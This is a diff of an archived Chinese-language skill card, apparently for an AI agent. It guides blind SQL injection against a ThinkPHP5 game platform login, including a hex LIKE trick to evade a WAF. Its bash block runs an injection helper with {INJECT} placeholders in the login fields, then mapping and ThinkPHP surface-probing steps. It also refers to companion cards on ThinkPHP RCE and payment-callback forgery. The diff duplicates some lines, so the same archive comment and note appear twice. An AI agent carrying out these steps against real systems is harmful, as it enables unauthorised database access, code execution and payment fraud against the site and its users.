@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/whgame-tp5-login-sqli/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/whgame-tp5-login-sqli/SKILL.md on 2026-10-21 -->
+
 ---
 name: whgame-tp5-login-sqli
 description: >-
@@ -10,6 +12,9 @@ description: >-
  hex LIKE 绕 WAF 时使用。ThinkPHP RCE/Client-IP 仍走 ThinkPHP 卡；
  假支付走 payment-callback-forgery。
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/whgame-tp5-login-sqli`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/whgame-tp5-login-sqli/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/whgame-tp5-login-sqli`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/whgame-tp5-login-sqli/…')`，不要相对 `references/legacy/` 解析。
 
@@ -40,7 +45,7 @@ description: >-
 ```bash
 python3 tools/ops/whgame_blind_helper.py selftest
 python3 tools/ops/whgame_blind_helper.py oracle --url https://授权API/ \
- --plain 'Machine={INJECT}&login_machine={INJECT}&protocal=167&username=test&password=<REDACTED>' \
+ --plain 'Machine={INJECT}&login_machine={INJECT}&protocal=167&username=test&password=x&token=' \
  --case <案卷>
 python3 tools/ops/whgame_blind_helper.py map --url https://授权API/ --plain '...' --case <案卷>
 python3 tools/ops/thinkphp_surface_probe.py -u https://授权API --case <案卷>
